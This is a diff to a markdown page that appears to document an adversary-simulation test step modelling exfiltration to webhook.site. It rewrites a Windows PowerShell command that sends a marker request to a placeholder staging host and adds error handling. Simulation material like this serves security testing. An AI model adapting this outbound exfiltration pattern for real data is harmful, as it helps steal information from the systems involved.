@@ -114,7 +114,10 @@ echo '[CortexSim][SAFE-MODE] SIM-ASM-005 step-04 — modeling webhook.site exfil
 **windows**
 
 ```bash
-powershell.exe -NoProfile -Command "try { Invoke-WebRequest -UseBasicParsing -Uri http://%STAGE_HOST%/cortexsim-asm-005-exfil-marker -TimeoutSec 5 } catch { }"
+$h = if ($env:STAGE_HOST) { $env:STAGE_HOST } else { '127.0.0.1' }
+try { Invoke-WebRequest -UseBasicParsing -TimeoutSec 5 -Uri "http://$h/cortexsim-asm-005-exfil-marker" -ErrorAction Stop | Out-Null }
+catch { Write-Error ("exfil marker request to {0} failed: {1}" -f $h, $_.Exception.Message); exit 1 }
+Write-Output 'cortexsim-asm-005-exfil-marker-sent'
 ```
 
 </details>
